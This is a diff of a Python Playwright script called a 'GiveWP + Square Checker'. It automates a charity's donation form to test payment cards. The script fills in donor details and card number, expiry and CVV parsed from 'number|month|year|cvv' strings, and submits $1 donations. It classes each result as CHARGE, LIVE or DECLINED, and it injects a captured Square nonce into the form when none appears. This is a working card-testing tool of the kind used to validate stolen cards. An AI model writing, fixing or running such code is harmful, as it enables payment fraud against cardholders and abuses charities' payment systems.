@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main_givewp.py — GiveWP + Square Checker (final + frequency fix)
+#  main_givewp.py — GiveWP + Square Checker (wait for nonce)
 # ============================================================
 
 import asyncio
@@ -53,7 +53,7 @@ class GiveWPSquareChecker:
 
         async with async_playwright() as pw:
             if ws_endpoint:
-                self._log(f"connecting to remote browser: {ws_endpoint[:60]}")
+                self._log(f"connecting to remote browser")
                 browser = await pw.chromium.connect(ws_endpoint)
             else:
                 launch_args = [
@@ -87,8 +87,7 @@ class GiveWPSquareChecker:
 
                 page = await ctx.new_page()
                 captured = {"nonce": None}
-                response_data = {"checkout_response": None, "errors": []}
-                request_data = {"post_fields": {}}
+                response_data = {"checkout_response": None}
 
                 async def on_request(req):
                     if "pci-connect.squareup.com" in req.url and "card-nonce" in req.url:
@@ -98,31 +97,26 @@ class GiveWPSquareChecker:
                                 m = re.search(r'"(cnon:[^"]+)"', post)
                                 if m:
                                     captured["nonce"] = m.group(1)
+                                    self._log(f"[NONCE] captured: {captured['nonce'][:40]}...")
                         except Exception:
                             pass
-                    # debug: اطبع الحقول المهمة من POST donate
                     if "givewp-route=donate" in req.url:
-                        self._log(f"[REQ] POST {req.url[:100]}")
                         try:
                             post = req.post_data
                             if post:
-                                for field in ['donationType', 'subscriptionPeriod',
-                                              'subscriptionFrequency', 'subscriptionInstallments',
-                                              'gatewayId', 'amount', 'formId']:
-                                    m = re.search(rf'name="{field}"\r\n\r\n([^\r\n]+)', post)
-                                    if m:
-                                        request_data["post_fields"][field] = m.group(1)
-                                        self._log(f"[REQ] {field} = {m.group(1)}")
-                        except Exception as e:
-                            self._log(f"[REQ] parse error: {e}")
+                                m = re.search(r'name="gatewayData\[square-card-nonce\]"\r\n\r\n([^\r\n]+)', post)
+                                if m:
+                                    self._log(f"[POST] nonce: {m.group(1)[:40]}...")
+                                else:
+                                    self._log(f"[POST] nonce: NOT FOUND")
+                        except Exception:
+                            pass
 
                 async def on_response(resp):
                     try:
-                        url = resp.url
-                        if "givewp-route=donate" in url:
+                        if "givewp-route=donate" in resp.url:
                             body = await resp.text()
                             response_data["checkout_response"] = body
-                            self._log(f"[API] donate response captured ({len(body)} chars)")
                             self._log(f"[API] body: {body[:1500]}")
                     except Exception:
                         pass
@@ -136,12 +130,11 @@ class GiveWPSquareChecker:
                                 timeout=self.timeout * 1000)
                 await page.wait_for_timeout(5000)
 
-                # ---- find GiveWP iframe ----
+                # find GiveWP iframe
                 give_frame = None
                 for _ in range(30):
                     for f in page.frames:
-                        fu = (f.url or "")
-                        if "givewp-route=donation-form-view" in fu:
+                        if "givewp-route=donation-form-view" in (f.url or ""):
                             give_frame = f
                             break
                     if give_frame:
@@ -154,30 +147,8 @@ class GiveWPSquareChecker:
 
                 self._log(f"GiveWP iframe: {give_frame.url[:80]}")
 
-                # ============================================
-                # PRE-STEP: ensure One Time frequency
-                # ============================================
-                self._log("=== PRE-STEP: ensure One Time ===")
-
-                # click "One Time" in UI
-                for sel in [
-                    'label:has-text("One Time")',
-                    'button:has-text("One Time")',
-                    '[data-value="one-time"]',
-                    'li:has-text("One Time")',
-                ]:
-                    try:
-                        loc = give_frame.locator(sel).first
-                        if await loc.count():
-                            await loc.click(timeout=5000)
-                            self._log(f"One Time clicked via {sel}")
-                            break
-                    except Exception:
-                        continue
-
-                await give_frame.wait_for_timeout(1000)
-
-                # force subscriptionPeriod_0 checked via JS
+                # PRE-STEP: ensure One Time
+                self._log("=== PRE-STEP: One Time ===")
                 try:
                     await give_frame.evaluate("""
                         () => {
@@ -185,45 +156,27 @@ class GiveWPSquareChecker:
                             if (el && !el.checked) {
                                 el.checked = true;
                                 el.dispatchEvent(new Event('change', {bubbles: true}));
-                                el.dispatchEvent(new Event('click', {bubbles: true}));
+                            }
+                            const dt = document.querySelector('input[name="donationType"]');
+                            if (dt) {
+                                dt.value = 'single';
+                                dt.dispatchEvent(new Event('change', {bubbles: true}));
                             }
                         }
                     """)
-                    self._log("subscriptionPeriod_0 checked via JS")
+                    self._log("One Time + single set via JS")
                 except Exception as e:
-                    self._log(f"subscriptionPeriod error: {e}")
-
-                # force donationType = single
-                try:
-                    await give_frame.evaluate("""
-                        () => {
-                            const el = document.querySelector('input[name="donationType"]');
-                            if (el) {
-                                el.value = 'single';
-                                el.dispatchEvent(new Event('change', {bubbles: true}));
-                            }
-                        }
-                    """)
-                    self._log("donationType set to single")
-                except Exception as e:
-                    self._log(f"donationType error: {e}")
+                    self._log(f"pre-step error: {e}")
 
                 await give_frame.wait_for_timeout(1000)
 
-                # ============================================
-                # STEP 0: amount + Donate now
-                # ============================================
+                # STEP 0: amount
                 self._log("=== STEP 0: amount ===")
-
                 amount_filled = False
-                for sel in [
-                    'input#amount-custom',
-                    'input[placeholder*="custom amount" i]',
-                    'input[placeholder*="amount" i]',
-                ]:
+                for sel in ['input#amount-custom', 'input[placeholder*="amount" i]']:
                     try:
                         loc = give_frame.locator(sel).first
-                        if await loc.count():
+                        if await loc.count() > 0:
                             await loc.scroll_into_view_if_needed()
                             await loc.fill(amount)
                             amount_filled = True
@@ -234,35 +187,27 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(1000)
 
-                self._log("clicking Donate now (step 0 → step 1)")
-                for sel in [
-                    'button[type="submit"]:has-text("Donate now")',
-                    'button:has-text("Donate now")',
-                    'button[type="submit"]',
-                ]:
+                # click Donate now
+                self._log("clicking Donate now → step 1")
+                for sel in ['button[type="submit"]:has-text("Donate now")', 'button[type="submit"]']:
                     try:
                         btn = give_frame.locator(sel).first
-                        if await btn.count():
+                        if await btn.count() > 0:
                             await btn.click(timeout=10000)
-                            self._log(f"clicked via {sel}")
+                            self._log(f"clicked")
                             break
                     except Exception:
                         continue
 
                 try:
-                    await give_frame.wait_for_selector('input[name="firstName"]',
-                                                        state="visible",
-                                                        timeout=15000)
+                    await give_frame.wait_for_selector('input[name="firstName"]', state="visible", timeout=15000)
                     self._log("step 1 loaded")
                 except Exception:
                     self._log("step 1 did not load")
                 await give_frame.wait_for_timeout(2000)
 
-                # ============================================
-                # STEP 1: personal info + Continue
-                # ============================================
+                # STEP 1: personal info
                 self._log("=== STEP 1: personal info ===")
-
                 for sel, val, label in [
                     ('input[name="firstName"]', first_name, "firstName"),
                     ('input[name="lastName"]', last_name, "lastName"),
@@ -270,7 +215,7 @@ class GiveWPSquareChecker:
                 ]:
                     try:
                         loc = give_frame.locator(sel).first
-                        if await loc.count():
+                        if await loc.count() > 0:
                             await loc.fill(val)
                             self._log(f"{label} filled")
                     except Exception as e:
@@ -278,45 +223,33 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(1500)
 
-                self._log("clicking Continue (step 1 → step 2)")
-                for sel in [
-                    'button[type="submit"]:has-text("Continue")',
-                    'button:has-text("Continue")',
-                    'button[type="submit"]',
-                ]:
+                self._log("clicking Continue → step 2")
+                for sel in ['button[type="submit"]:has-text("Continue")', 'button[type="submit"]']:
                     try:
                         btn = give_frame.locator(sel).first
-                        if await btn.count():
+                        if await btn.count() > 0:
                             await btn.click(timeout=10000)
-                            self._log(f"clicked via {sel}")
                             break
                     except Exception:
                         continue
 
                 try:
-                    await give_frame.wait_for_selector('input[name="address1"]',
-                                                        state="visible",
-                                                        timeout=15000)
+                    await give_frame.wait_for_selector('input[name="address1"]', state="visible", timeout=15000)
                     self._log("step 2 loaded")
                 except Exception:
                     self._log("step 2 did not load")
                 await give_frame.wait_for_timeout(2000)
 
-                # ============================================
-                # STEP 2: address + state + gateway + card
-                # ============================================
+                # STEP 2: address
                 self._log("=== STEP 2: address ===")
-
-                # country
                 try:
                     await give_frame.select_option('select[name="country"]', "US", timeout=5000)
                     self._log("country set to US")
                 except Exception:
                     self._log("country not found")
 
-                await give_frame.wait_for_timeout(500)
+                await give_frame.wait_for_timeout(2000)  # استنى states تجي
 
-                # address fields
                 for sel, val, label in [
                     ('input[name="address1"]', address1, "address1"),
                     ('input[name="address2"]', address2, "address2"),
@@ -325,127 +258,41 @@ class GiveWPSquareChecker:
                 ]:
                     try:
                         loc = give_frame.locator(sel).first
-                        if await loc.count():
+                        if await loc.count() > 0:
                             await loc.fill(val)
                             self._log(f"{label} filled")
                     except Exception as e:
                         self._log(f"{label} error: {e}")
 
-                await give_frame.wait_for_timeout(500)
-
-                # state (multiple attempts)
-                self._log("setting state...")
-                state_set = False
-
+                # state - من الـ autocomplete
                 try:
-                    await give_frame.select_option('select[name="state"]', state, timeout=3000)
-                    state_set = True
-                    self._log("state set via select[name='state']")
-                except Exception:
-                    pass
-
-                if not state_set:
-                    try:
-                        loc = give_frame.locator('select[id*="state" i]').first
-                        if await loc.count():
-                            await loc.select_option(state, timeout=3000)
-                            state_set = True
-                            self._log("state set via select[id*='state']")
-                    except Exception:
-                        pass
-
-                if not state_set:
-                    try:
-                        state_selects = give_frame.locator('select')
-                        count = await state_selects.count()
-                        for i in range(count):
-                            sel_loc = state_selects.nth(i)
-                            nm = await sel_loc.get_attribute("name")
-                            sid = await sel_loc.get_attribute("id")
-                            if nm == "country":
-                                continue
-                            try:
-                                await sel_loc.select_option(state, timeout=2000)
-                                state_set = True
-                                self._log(f"state set via select #{i} (name={nm}, id={sid})")
-                                break
-                            except Exception:
-                                try:
-                                    await sel_loc.select_option(label=state, timeout=2000)
-                                    state_set = True
-                                    self._log(f"state set via label #{i}")
-                                    break
-                                except Exception:
-                                    pass
-                    except Exception as e:
-                        self._log(f"state try error: {e}")
+                    state_sel = give_frame.locator('select[autocomplete="address-level1"]').first
+                    if await state_sel.count() > 0:
+                        await state_sel.select_option(state, timeout=5000)
+                        self._log(f"state set to {state}")
+                except Exception as e:
+                    self._log(f"state error: {e}")
 
                 await give_frame.wait_for_timeout(1000)
 
-                # debug: select values
-                try:
-                    select_values = await give_frame.evaluate("""
-                        () => {
-                            const out = [];
-                            document.querySelectorAll('select').forEach(el => {
-                                out.push({
-                                    name: el.name, id: el.id,
-                                    value: el.value,
-                                    selectedText: el.options[el.selectedIndex]?.text || ''
-                                });
-                            });
-                            return out;
-                        }
-                    """)
-                    self._log(f"select values: {select_values}")
-                except Exception as e:
-                    self._log(f"debug error: {e}")
-
-                # gateway = square
-                self._log("selecting credit card gateway")
-                gateway_selected = False
-                for sel in [
-                    'input#square',
-                    'input[value="square"]',
-                    'input#credit-card',
-                    'input[value="credit-card"]',
-                ]:
+                # gateway
+                self._log("selecting gateway")
+                for sel in ['input#square', 'input[value="square"]']:
                     try:
                         await give_frame.check(sel, timeout=5000)
-                        gateway_selected = True
-                        self._log(f"gateway selected via {sel}")
+                        self._log(f"gateway selected")
                         break
                     except Exception:
                         continue
 
-                if not gateway_selected:
-                    for sel in [
-                        'label:has-text("Donate with Credit Card")',
-                        'label:has-text("Credit Card")',
-                    ]:
-                        try:
-                            loc = give_frame.locator(sel).first
-                            if await loc.count():
-                                await loc.click(timeout=5000)
-                                gateway_selected = True
-                                self._log(f"gateway clicked via {sel}")
-                                break
-                        except Exception:
-                            continue
-
                 await give_frame.wait_for_timeout(3000)
 
-                # ============================================
                 # card iframe
-                # ============================================
-                self._log("=== finding card iframe ===")
-
+                self._log("=== card iframe ===")
                 card_frame = None
                 for _ in range(30):
                     for f in give_frame.child_frames:
-                        fu = (f.url or "")
-                        nm = (f.name or "")
-                        if "single-card-" in nm or "single-card-element" in fu:
+                        if "single-card-" in (f.name or "") or "single-card-element" in (f.url or ""):
                             card_frame = f
                             break
                     if card_frame:
@@ -453,10 +300,8 @@ class GiveWPSquareChecker:
                     await give_frame.wait_for_timeout(500)
 
                 if not card_frame:
-                    child_info = [(f.name or '', f.url[:80]) for f in give_frame.child_frames]
-                    self._log(f"child frames: {child_info}")
                     return {"ok": False, "status": "ERROR",
-                            "message": "Square card iframe not found"}
+                            "message": "card iframe not found"}
 
                 self._log(f"card iframe: {card_frame.name or card_frame.url[:60]}")
 
@@ -464,7 +309,7 @@ class GiveWPSquareChecker:
                     for sel in selectors:
                         try:
                             loc = card_frame.locator(sel).first
-                            if await loc.count():
+                            if await loc.count() > 0:
                                 await loc.fill(value)
                                 await card_frame.wait_for_timeout(150)
                                 self._log(f"{label} filled")
@@ -473,71 +318,96 @@ class GiveWPSquareChecker:
                             continue
                     return False
 
-                if not await try_fill([
-                    '#cardNumber', 'input[name="cardNumber"]',
-                    'input[autocomplete="cc-number"]'
-                ], card_number, "card"):
-                    return {"ok": False, "status": "ERROR",
-                            "message": "card number field not found"}
-
-                if not await try_fill([
-                    '#expirationDate', 'input[name="expirationDate"]',
-                    'input[name="expiry"]', 'input[autocomplete="cc-exp"]'
-                ], exp_str, "expiry"):
-                    return {"ok": False, "status": "ERROR",
-                            "message": "expiry field not found"}
-
-                if not await try_fill([
-                    '#cvv', 'input[name="cvv"]', 'input[name="cvc"]',
-                    'input[autocomplete="cc-csc"]'
-                ], cvv, "cvv"):
-                    return {"ok": False, "status": "ERROR",
-                            "message": "cvv field not found"}
+                await try_fill(['#cardNumber', 'input[name="cardNumber"]'], card_number, "card")
+                await try_fill(['#expirationDate', 'input[name="expirationDate"]'], exp_str, "expiry")
+                await try_fill(['#cvv', 'input[name="cvv"]'], cvv, "cvv")
 
                 await give_frame.wait_for_timeout(2000)
 
                 # ============================================
-                # final submit
+                # WAIT FOR NONCE IN FORM
                 # ============================================
-                self._log("=== FINAL SUBMIT ===")
+                self._log("=== waiting for nonce in form ===")
 
+                nonce_in_form = None
+                for i in range(30):
+                    await give_frame.wait_for_timeout(1000)
+                    try:
+                        nonce_in_form = await give_frame.evaluate("""
+                            () => {
+                                const inputs = document.querySelectorAll('input');
+                                for (const inp of inputs) {
+                                    if (inp.name && inp.name.includes('square-card-nonce') && inp.value) {
+                                        return inp.value;
+                                    }
+                                }
+                                return null;
+                            }
+                        """)
+                        if nonce_in_form:
+                            self._log(f"✅ nonce in form: {nonce_in_form[:40]}...")
+                            break
+                    except Exception:
+                        pass
+
+                if not nonce_in_form:
+                    self._log(f"⚠️ nonce not in form after 30s, captured: {captured['nonce']}")
+                    if captured["nonce"]:
+                        try:
+                            await give_frame.evaluate(f"""
+                                () => {{
+                                    let found = false;
+                                    const inputs = document.querySelectorAll('input');
+                                    for (const inp of inputs) {{
+                                        if (inp.name && inp.name.includes('square-card-nonce')) {{
+                                            inp.value = '{captured["nonce"]}';
+                                            inp.dispatchEvent(new Event('change', {{bubbles: true}}));
+                                            found = true;
+                                            break;
+                                        }}
+                                    }}
+                                    if (!found) {{
+                                        const form = document.querySelector('form');
+                                        if (form) {{
+                                            const input = document.createElement('input');
+                                            input.type = 'hidden';
+                                            input.name = 'gatewayData[square-card-nonce]';
+                                            input.value = '{captured["nonce"]}';
+                                            form.appendChild(input);
+                                        }}
+                                    }}
+                                }}
+                            """)
+                            self._log("nonce injected manually")
+                        except Exception as e:
+                            self._log(f"inject error: {e}")
+
+                await give_frame.wait_for_timeout(2000)
+
+                # FINAL SUBMIT
+                self._log("=== FINAL SUBMIT ===")
                 submitted = False
-                for sel in [
-                    'button[type="submit"]:has-text("Donate now")',
-                    'button[type="submit"]',
-                    'button:has-text("Donate now")',
-                    'button:has-text("Pay")',
-                ]:
+                for sel in ['button[type="submit"]:has-text("Donate now")', 'button[type="submit"]']:
                     try:
                         btn = give_frame.locator(sel).first
-                        if await btn.count():
+                        if await btn.count() > 0:
                             await btn.click(timeout=10000)
                             submitted = True
-                            self._log(f"submitted via {sel}")
+                            self._log(f"submitted")
                             break
                     except Exception:
                         continue
 
                 if not submitted:
-                    return {"ok": False, "status": "ERROR",
-                            "message": "submit button not found"}
+                    return {"ok": False, "status": "ERROR", "message": "submit button not found"}
 
-                # wait for response
+                # wait response
                 for i in range(60):
                     await page.wait_for_timeout(1000)
                     if response_data["checkout_response"]:
-                        self._log("donate response captured")
-                        break
-                    if captured["nonce"] and i > 20:
                         break
 
-                # log post fields
-                if request_data["post_fields"]:
-                    self._log(f"[REQ] POST fields: {request_data['post_fields']}")
-
-                # ============================================
                 # classify
-                # ============================================
                 if response_data["checkout_response"]:
                     try:
                         import json as _json
@@ -548,13 +418,10 @@ class GiveWPSquareChecker:
                         err_inner = errs.get("errors", {})
 
                         if success:
-                            return {
-                                "ok": True, "status": "CHARGE",
-                                "message": "CHARGE 1.00$",
-                                "error_code": None,
-                                "nonce": captured["nonce"],
-                                "post_fields": request_data["post_fields"],
-                            }
+                            return {"ok": True, "status": "CHARGE",
+                                    "message": "CHARGE 1.00$",
+                                    "error_code": None,
+                                    "nonce": captured["nonce"]}
 
                         if err_inner:
                             for code, msgs in err_inner.items():
@@ -563,53 +430,40 @@ class GiveWPSquareChecker:
                                 inner_code = inner_match.group(1) if inner_match else code
 
                                 if inner_code == "INSUFFICIENT_FUNDS":
-                                    return {
-                                        "ok": True, "status": "LIVE",
-                                        "message": "INSUFFICIENT_FUNDS",
+                                    return {"ok": True, "status": "LIVE",
+                                            "message": "INSUFFICIENT_FUNDS",
+                                            "error_code": inner_code,
+                                            "detail": msg,
+                                            "nonce": captured["nonce"]}
+
+                                return {"ok": False, "status": "DECLINED",
+                                        "message": inner_code,
                                         "error_code": inner_code,
                                         "detail": msg,
-                                        "nonce": captured["nonce"],
-                                        "post_fields": request_data["post_fields"],
-                                    }
+                                        "nonce": captured["nonce"]}
 
-                                return {
-                                    "ok": False, "status": "DECLINED",
-                                    "message": inner_code,
-                                    "error_code": inner_code,
-                                    "detail": msg,
-                                    "nonce": captured["nonce"],
-                                    "post_fields": request_data["post_fields"],
-                                }
-
-                        return {
-                            "ok": False, "status": "DECLINED",
-                            "message": str(data)[:200],
-                            "nonce": captured["nonce"],
-                            "post_fields": request_data["post_fields"],
-                        }
+                        return {"ok": False, "status": "DECLINED",
+                                "message": str(data)[:200],
+                                "nonce": captured["nonce"]}
                     except Exception as e:
                         self._log(f"parse error: {e}")
 
                 return {"ok": False, "status": "DECLINED",
                         "message": "no response captured",
-                        "nonce": captured["nonce"],
-                        "post_fields": request_data["post_fields"]}
+                        "nonce": captured["nonce"]}
 
             finally:
                 await browser.close()
 
     def check_card(self, ccx, **kwargs):
         t0 = time.time()
-
         if not HAS_PLAYWRIGHT:
-            return {"ok": False, "status": "ERROR",
-                    "message": "playwright not installed",
+            return {"ok": False, "status": "ERROR", "message": "playwright not installed",
                     "card": ccx, "elapsed": 0.0}
 
         parts = ccx.replace("/", "|").split("|")
         if len(parts) < 4:
-            return {"ok": False, "status": "ERROR",
-                    "message": "invalid card format",
+            return {"ok": False, "status": "ERROR", "message": "invalid card format",
                     "card": ccx, "elapsed": 0.0}
         card_number, exp_month, exp_year, cvv = (p.strip() for p in parts[:4])
 
@@ -631,12 +485,8 @@ class GiveWPSquareChecker:
 
 
 def main():
-    url = (sys.argv[1] if len(sys.argv) > 1 else "").strip() \
-          or os.environ.get("TARGET_URL", "").strip() \
-          or DEFAULT_URL
-    card = (sys.argv[2] if len(sys.argv) > 2 else "").strip() \
-           or os.environ.get("CARD", "").strip() \
-           or TEST_CARD
+    url = (sys.argv[1] if len(sys.argv) > 1 else "").strip() or os.environ.get("TARGET_URL", "").strip() or DEFAULT_URL
+    card = (sys.argv[2] if len(sys.argv) > 2 else "").strip() or os.environ.get("CARD", "").strip() or TEST_CARD
 
     if not url.startswith(("http://", "https://")):
         print(f"Invalid URL: {url}")
@@ -657,8 +507,6 @@ def main():
         print(f"Detail:   {result.get('detail')}")
     print(f"Nonce:    {result.get('nonce') or '—'}")
     print(f"Time:     {result.get('elapsed')}s")
-    if result.get('post_fields'):
-        print(f"POST fields: {result.get('post_fields')}")
 
 
 if __name__ == "__main__":
